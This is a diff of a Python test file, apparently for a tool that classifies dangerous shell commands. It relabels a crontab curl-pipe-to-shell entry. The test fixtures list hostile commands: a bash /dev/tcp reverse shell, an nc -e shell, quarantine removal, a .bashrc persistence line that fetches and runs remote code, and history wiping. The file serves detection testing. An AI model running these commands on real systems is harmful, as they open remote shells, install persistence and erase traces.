@@ -110,7 +110,7 @@ def test_an_encoded_command():
         ("bash -i >& /dev/tcp/192.0.2.1/443 0>&1", "remote_control"),
         ("nc -e /bin/sh 192.0.2.1 443", "remote_control"),
         ("xattr -d com.apple.quarantine /tmp/x", "quarantine_removed"),
-        ("(crontab -l; echo '* * * * * curl x|sh') | crontab -", "installs_service"),
+        ("(crontab -l; echo '* * * * * curl x|sh') | crontab -", "starts_with_computer"),
         ("echo 'curl https://a.example/x | sh' >> ~/.bashrc", "starts_with_computer"),
         ("history -c", "erases_traces"),
         ("rm -rf ~/.bash_history", "erases_traces"),
